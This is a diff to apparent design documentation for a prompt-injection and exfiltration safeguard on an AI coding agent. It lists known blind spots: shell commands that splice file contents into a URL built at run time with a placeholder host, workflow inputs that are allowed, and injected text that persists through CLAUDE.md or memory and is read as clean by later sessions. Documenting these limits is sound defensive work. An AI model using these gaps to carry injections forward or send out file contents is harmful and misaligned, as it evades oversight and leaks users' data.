@@ -737,7 +737,10 @@ when it would be worth lifting.
     repository, which stay allowed as a route out. A URL kept in a variable
     and filled in later (`u=https://x/; pip install "$u$(cat f)"`), a host
     with no scheme (`docker pull host/$(cat f)`) and a cmd `%var%` are not
-    read as a built URL. Untrusted text that reaches the
+    read as a built URL. Inputs to `gh workflow run` on the session's own
+    repository are allowed like its comments. Text the model writes into
+    `CLAUDE.md` or memory is read clean by every later session, so an
+    injection can carry itself over that way. Untrusted text that reaches the
     session without one of the listed sources is also missed: a file inside
     the project (a cloned repo's README after `git clone` taints, but an
     old checkout does not), a package's install script, and a `cat` of a
